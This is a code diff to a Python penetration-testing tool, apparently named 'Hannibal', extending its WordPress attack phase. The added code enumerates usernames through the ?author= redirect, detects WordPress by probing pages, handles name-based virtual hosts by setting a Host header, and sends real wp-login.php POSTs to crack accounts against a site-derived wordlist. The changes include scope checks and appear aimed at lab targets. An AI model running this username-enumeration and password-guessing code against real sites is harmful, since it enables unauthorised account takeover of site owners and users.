@@ -35,6 +35,8 @@ from .types import Finding
 class Page:
     ok: bool
     text: str
+    location: str = ""   # Location header on a redirect (not auto-followed)
+    status: int = 0
 
 
 @dataclass
@@ -106,12 +108,44 @@ def enum_wp_users(base: str, get: GetFn, max_ids: int = 10) -> List[str]:
     if not users:
         for i in range(1, max_ids + 1):
             pg = get(base.rstrip("/") + f"/?author={i}")
-            if not pg.ok:
-                continue
-            m = re.search(r"/author/([A-Za-z0-9._\-]+)", pg.text or "")
+            # the username leaks in the author-archive redirect (Location) or,
+            # if the redirect was followed, in the body
+            m = re.search(r"/author/([A-Za-z0-9._\-]+)",
+                          (pg.location or "") + " " + (pg.text or ""))
             if m and m.group(1) not in users:
                 users.append(m.group(1))
     return users
+
+
+_WP_MARKERS = ("wp-content", "wp-includes", "wp-login", "/wp-json",
+               "wordpress", 'name="loginform"', "wp-submit")
+
+
+def http_is_wordpress(base: str, get: GetFn) -> bool:
+    """Probe the site directly for WordPress markers — so detection does not
+    depend on whatweb being installed or on recon having fingerprinted it."""
+    for path in ("/", "/wp-login.php"):
+        pg = get(base.rstrip("/") + path)
+        hay = (pg.text or "").lower()
+        if any(mark in hay for mark in _WP_MARKERS):
+            return True
+    return False
+
+
+def redirect_host(ip_base: str, get: GetFn) -> Optional[str]:
+    """If the IP redirects to a name-based virtual host (e.g. http://dc-2/),
+    return that hostname so requests can carry it as a Host header while still
+    connecting to the in-scope IP. None if there is no such redirect."""
+    pg = get(ip_base)
+    loc = pg.location or ""
+    m = re.match(r"https?://([^/:]+)", loc)
+    if not m:
+        return None
+    host = m.group(1)
+    # only treat it as a vhost if it's a name, not the same IP
+    if re.match(r"\d+\.\d+\.\d+\.\d+$", host):
+        return None
+    return host
 
 
 def site_wordlist(base: str, get: GetFn, extra_paths: Tuple[str, ...] = (),
@@ -163,16 +197,22 @@ def try_logins(base: str, users: List[str], words: List[str], post: PostFn,
 def attack_wordpress(findings: List[Finding], host: str, get: GetFn, post: PostFn,
                      scope_ok: Optional[Callable[[str], bool]] = None,
                      min_word_len: int = 4, word_cap: int = 400,
-                     max_attempts: int = 2000, delay: float = 0.0) -> List[Finding]:
+                     max_attempts: int = 2000, delay: float = 0.0,
+                     base: Optional[str] = None) -> List[Finding]:
     """Enumerate users, build a site wordlist, test logins -> credential findings.
 
     Returns a `credential` finding per cracked account. If users were found but
     nothing cracked, returns a single `note` so the report shows the attempt was
-    made (honest about what was tried), rather than staying silent."""
-    if not is_wordpress(findings, host):
-        return []
-    base = web_base(findings, host)
+    made (honest about what was tried), rather than staying silent.
+
+    WordPress is confirmed from recon OR by probing the site directly, so the
+    phase works even when whatweb isn't installed. `base` overrides the derived
+    URL (used for virtual-host handling)."""
+    if base is None:
+        base = web_base(findings, host)
     if scope_ok is not None and not scope_ok(base):
+        return []
+    if not is_wordpress(findings, host) and not http_is_wordpress(base, get):
         return []
     users = enum_wp_users(base, get)
     if not users:
@@ -238,11 +278,25 @@ def sim_post(url: str, data: Dict[str, str]) -> LoginResult:
 
 
 def make_scoped_get(guard, timeout: float = 6.0,
-                    headers: Optional[dict] = None) -> GetFn:
-    """Real GET for --execute: in-scope only; returns body text (capped)."""
+                    headers: Optional[dict] = None,
+                    host_header: Optional[str] = None) -> GetFn:
+    """Real GET for --execute: in-scope only; returns body text (capped).
+
+    Redirects are NOT auto-followed — the Location is returned instead, so a
+    virtual-host redirect can be read without chasing an unresolvable hostname.
+    When `host_header` is set, requests carry that Host header while still
+    connecting to the in-scope IP (name-based vhost access, scope-safe)."""
     import urllib.request
     import urllib.error
     extra = dict(headers or {})
+    if host_header:
+        extra["Host"] = host_header
+
+    class _Keep(urllib.request.HTTPRedirectHandler):
+        def redirect_request(self, *a, **k):
+            return None   # don't follow; surface the Location to the caller
+
+    opener = urllib.request.build_opener(_Keep)
 
     def get(url: str) -> Page:
         if guard.why_out_of_scope(url) is not None:
@@ -250,27 +304,33 @@ def make_scoped_get(guard, timeout: float = 6.0,
         try:
             req = urllib.request.Request(
                 url, headers={"User-Agent": "Hannibal", **extra})
-            with urllib.request.urlopen(req, timeout=timeout) as r:  # noqa: S310
+            with opener.open(req, timeout=timeout) as r:  # noqa: S310
                 body = r.read(200_000)
                 status = getattr(r, "status", 200)
                 return Page(status in (200, 301, 302),
-                            body.decode("utf-8", "replace"))
+                            body.decode("utf-8", "replace"),
+                            location=r.headers.get("Location", "") or "",
+                            status=status)
         except urllib.error.HTTPError as he:
             try:
-                return Page(False, he.read(200_000).decode("utf-8", "replace"))
+                txt = he.read(200_000).decode("utf-8", "replace")
             except Exception:
-                return Page(False, "")
+                txt = ""
+            return Page(he.code in (301, 302), txt,
+                        location=he.headers.get("Location", "") or "",
+                        status=he.code)
         except Exception:
             return Page(False, "")
 
     return get
 
 
-def make_scoped_post(guard, timeout: float = 6.0) -> PostFn:
+def make_scoped_post(guard, timeout: float = 6.0,
+                     host_header: Optional[str] = None) -> PostFn:
     """Real wp-login.php POST for --execute: in-scope only. Success is read from
     the WordPress login cookie (set only on a valid login), with a 302-to-wp-admin
     fallback. Each attempt uses a fresh cookie jar so a prior session can't make a
-    later attempt look authenticated."""
+    later attempt look authenticated. `host_header` carries the virtual host."""
     import http.cookiejar
     import urllib.error
     import urllib.parse
@@ -283,11 +343,12 @@ def make_scoped_post(guard, timeout: float = 6.0) -> PostFn:
         opener = urllib.request.build_opener(
             urllib.request.HTTPCookieProcessor(cj))
         body = urllib.parse.urlencode(data).encode()
-        req = urllib.request.Request(
-            url, data=body,
-            headers={"User-Agent": "Hannibal",
-                     "Content-Type": "application/x-www-form-urlencoded",
-                     "Cookie": "wordpress_test_cookie=WP+Cookie+check"})
+        hdrs = {"User-Agent": "Hannibal",
+                "Content-Type": "application/x-www-form-urlencoded",
+                "Cookie": "wordpress_test_cookie=WP+Cookie+check"}
+        if host_header:
+            hdrs["Host"] = host_header
+        req = urllib.request.Request(url, data=body, headers=hdrs)
         location = ""
         try:
             with opener.open(req, timeout=timeout) as resp:  # noqa: S310
